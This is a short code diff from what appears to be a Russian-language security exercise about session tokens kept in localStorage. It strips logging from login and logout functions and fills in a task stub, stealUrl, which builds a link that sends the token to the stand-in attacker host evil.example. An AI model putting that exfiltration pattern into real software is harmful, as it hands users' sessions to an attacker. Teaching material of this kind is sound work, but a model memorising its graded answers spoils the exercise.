@@ -39,13 +39,11 @@ function Session() {
   function login() {
     localStorage.setItem(TOKEN_KEY, TOKEN);
     setToken(localStorage.getItem(TOKEN_KEY));
-    console.log('login');
   }
 
   function logout() {
     localStorage.removeItem(TOKEN_KEY);
     setToken(null);
-    console.log('logout');
   }
 
   return (
@@ -95,8 +93,7 @@ const task1 = checkRun('Задание 1', <Session />, [
 //   https://evil.example/steal?t=<токен>
 // ============================================================
 function stealUrl(token: string): string {
-  // YOUR CODE HERE
-  return '';
+  return `https://evil.example/steal?t=${encodeURIComponent(token)}`;
 }
 const task2 = checkCalls('Задание 2', stealUrl, [
   {
